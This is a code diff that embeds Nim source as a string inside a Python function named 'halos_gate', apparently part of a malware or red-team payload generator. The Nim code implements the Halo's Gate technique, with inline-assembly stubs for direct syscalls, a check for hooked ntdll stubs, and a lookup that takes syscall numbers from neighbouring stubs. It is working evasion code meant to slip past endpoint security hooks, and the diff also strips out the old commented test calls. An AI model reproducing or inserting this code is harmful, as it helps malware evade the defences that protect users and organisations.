@@ -1,34 +1,37 @@
+
+def halos_gate():
+    return"""
 import winim/lean
 import winim/core
 
 proc ft_halo_syscall0(sysId: uint32,syscallAddr: pointer): int32 {.asmNoStackFrame.} =
-    asm """
+    asm \"\"\"
         xor %r10, %r10          
         mov %rcx, %rax
         jmp *%rdx               
-    """
+    \"\"\"
 
 proc ft_halo_syscall1(sysId: uint32,arg1: pointer,syscallAddr: pointer): int32 {.asmNoStackFrame.} =
-    asm """
+    asm \"\"\"
         mov %rdx, %r10      
         mov %rcx, %rax      
         jmp *%r8           
-    """
+    \"\"\"
 
 proc ft_halo_syscall2(sysId: uint32,arg1: pointer,arg2: pointer,syscallAddr: pointer): int32 {.asmNoStackFrame.} =
-    asm """
+    asm \"\"\"
         mov %rdx, %r10 
         mov %rcx, %rax
         jmp *%r9
-    """
+    \"\"\"
 
 proc ft_halo_syscall3(sysId: uint32,arg1: pointer,arg2: pointer,arg3: pointer,syscallAddr: pointer): int32 {.asmNoStackFrame.} =
-    asm """
+    asm \"\"\"
         mov %rdx, %r10
         mov %rcx, %rax
         mov 0x28(%rsp), %r11
         jmp *%r11
-    """
+    \"\"\"
 
 proc is_stub_hooked(p: ptr UncheckedArray[byte]): bool =
     # Un stub Nt sain commence toujours par : 4C 8B D1 B8
@@ -91,41 +94,5 @@ proc ft_halo_gate(ft_func: string, search_range: int = 20): (uint32, pointer) =
     
     return (0, nil)
 
-#############################################################################
-#       Valeurs de tests ci-dessous, inutile dans le code final             #
-#############################################################################
 
-# type PROCESSOR_NUMBER = object
-#   Group: uint16
-#   Number: uint8
-#   Reserved: uint8
-
-# var pn: PROCESSOR_NUMBER
-
-# let (sysId, sysAdr) = ft_halo_gate("NtGetCurrentProcessorNumberEx")
-
-# if sysAdr == nil:
-#   echo "Halo's Gate failed"
-# else:
-#   discard ft_halo_syscall1(sysId, addr pn, sysAdr)
-#   echo "CPU number = ", pn.Number
-#   echo "CPU group  = ", pn.Group
-
-# let (sysId, sysAdr) = ft_halo_gate("NtQueryTimerResolution")
-
-# var minRes: uint32
-# var maxRes: uint32
-# var curRes: uint32
-
-# let status =  ft_halo_syscall3(
-#   sysId,
-#   addr minRes,
-#   addr maxRes,
-#   addr curRes,
-#   sysAdr
-# )
-
-# echo "Status = ", status
-# echo "Min = ", minRes
-# echo "Max = ", maxRes
-# echo "Cur = ", curRes
+    """
